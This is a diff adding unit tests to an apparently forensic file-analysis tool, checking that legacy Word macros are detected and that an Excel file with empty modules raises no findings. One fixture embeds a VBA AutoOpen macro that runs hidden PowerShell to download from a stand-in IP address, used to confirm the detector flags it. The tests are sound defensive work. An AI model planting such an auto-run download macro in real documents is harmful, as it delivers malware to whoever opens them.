@@ -215,6 +215,23 @@ class Windows(_ti.Investigate):
         self.assertEqual([f for f in rep["findings"] if f["rule"]], [])
         self.assertIn("Compound files of kind 'legacy_word' are listed, not analysed: no rule was evaluated on their content", rep["limitations"])
 
+    def test_legacy_word_with_autoopen_macro(self):
+        src = ('Attribute VB_Name = "NewMacros"\r\nSub AutoOpen()\r\n  CreateObject("WScript.Shell").Run "powershell -w hidden -c iwr http://198.51.100.7/a'
+               ' -Password Hunter2pass"\r\nEnd Sub\r\n')
+        doc = CF.build([("WordDocument", b"\xec\xa5" + b"\0" * 5000)] + CF.vba_project([("NewMacros", src), ("ThisDocument", 'Attribute VB_Name = "ThisDocument"\r\n')]))
+        ts, rep = self._go(doc)
+        self.assertEqual(ts["e0.windows"]["state"], "completed")
+        self.assertEqual(sorted(f["rule"] for f in rep["findings"] if f["rule"]), ["ole_vba_autoexec", "ole_vba_macros", "ole_vba_suspicious_calls"])
+        auto = next(f for f in rep["findings"] if f["rule"] == "ole_vba_autoexec")
+        self.assertEqual((auto["severity"], auto["basis"][0]["locator"]), ("high", "Macros/VBA/NewMacros"))
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        self.assertNotIn("Hunter2pass", repr(rep))
+
+    def test_legacy_excel_with_attribute_only_modules_is_quiet(self):
+        xls = CF.build([("Workbook", b"\x09\x08" + b"\0" * 100)] + CF.vba_project([("ThisWorkbook", 'Attribute VB_Name = "ThisWorkbook"\r\n')], prefix="_VBA_PROJECT_CUR"))
+        _, rep = self._go(xls)
+        self.assertEqual([f["rule"] for f in rep["findings"] if f["rule"]], [])
+
     def test_mam_compressed_prefetch_is_reported_unsupported_not_guessed(self):
         self.start()
         ev = self.upload(b"MAM\x04" + struct.pack("<I", 4000) + os.urandom(200), "w10.pf")
